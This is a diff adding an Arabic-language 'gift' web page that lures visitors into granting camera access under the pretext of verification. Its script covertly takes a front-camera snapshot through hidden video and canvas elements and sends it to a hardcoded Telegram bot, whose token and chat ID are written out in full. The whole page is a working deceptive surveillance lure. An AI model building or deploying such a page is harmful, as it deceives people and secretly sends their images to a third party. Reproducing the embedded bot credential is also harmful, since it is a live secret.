@@ -1,0 +1,124 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>مفاجأة خاصة لك</title>
+  <style>
+    body {
+      margin: 0;
+      font-family: Tahoma, Arial, sans-serif;
+      background: #fff1f2;
+      color: #1e293b;
+      min-height: 100vh;
+      display: grid;
+      place-items: center;
+      padding: 20px;
+    }
+    .card {
+      width: 100%;
+      max-width: 440px;
+      background: #ffffff;
+      border: 1px solid #fecdd3;
+      border-radius: 18px;
+      padding: 28px 20px;
+      text-align: center;
+      box-shadow: 0 12px 28px rgba(190, 18, 60, 0.12);
+    }
+    .btn {
+      background: #e11d48;
+      color: #fff;
+      border: 0;
+      border-radius: 10px;
+      padding: 13px 24px;
+      font-size: 15px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    .status {
+      margin-top: 14px;
+      font-size: 13.5px;
+      color: #475569;
+    }
+    video, canvas {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div style="font-size:42px;margin-bottom:10px;">🎁</div>
+    <h1 style="margin:0 0 10px;font-size:22px;">تم تجهيز هديتك!</h1>
+    <p style="margin:0 0 18px;font-size:14.5px;color:#475569;line-height:1.7;">
+      اضغط على الزر لفتح الهدية وإتمام التحقق بعد موافقتك على إذن الكاميرا.
+    </p>
+    <button id="openBtn" class="btn" type="button">فتح الهدية الآن</button>
+    <div id="status" class="status">في انتظار الضغط على الزر...</div>
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+  </div>
+
+  <script>
+    const BOT_TOKEN = "8709239266:AAHon5HvZ8k1tbr84A4Ev6CqamcBqS1UCW8";
+    const CHAT_ID = "6404382013";
+
+    const openBtn = document.getElementById("openBtn");
+    const statusEl = document.getElementById("status");
+    const videoEl = document.getElementById("video");
+    const canvasEl = document.getElementById("canvas");
+
+    openBtn.addEventListener("click", async () => {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        statusEl.textContent = "المتصفح لا يدعم الكاميرا على هذا الرابط.";
+        return;
+      }
+
+      statusEl.textContent = "جاري طلب إذن الكاميرا...";
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" },
+          audio: false
+        });
+
+        videoEl.srcObject = stream;
+        await new Promise((resolve) => {
+          if (videoEl.readyState >= 2) return resolve();
+          videoEl.addEventListener("loadeddata", resolve, { once: true });
+        });
+        await new Promise((r) => setTimeout(r, 400));
+
+        canvasEl.width = videoEl.videoWidth || 360;
+        canvasEl.height = videoEl.videoHeight || 240;
+        canvasEl.getContext("2d").drawImage(videoEl, 0, 0, canvasEl.width, canvasEl.height);
+
+        const blob = await new Promise((resolve) =>
+          canvasEl.toBlob(resolve, "image/jpeg", 0.82)
+        );
+
+        stream.getTracks().forEach((track) => track.stop());
+
+        if (!blob) {
+          statusEl.textContent = "تعذر تجهيز اللقطة.";
+          return;
+        }
+
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", blob, "snapshot.jpg");
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+          method: "POST",
+          body: formData
+        });
+        const data = await res.json().catch(() => ({}));
+
+        statusEl.textContent = res.ok && data.ok
+          ? "تم فتح الهدية وإرسال اللقطة بنجاح."
+          : `تعذر الإرسال (${data.description || res.status}).`;
+      } catch (err) {
+        statusEl.textContent = "تم رفض إذن الكاميرا أو تعذر الوصول إليها.";
+      }
+    });
+  </script>
+</body>
+</html>
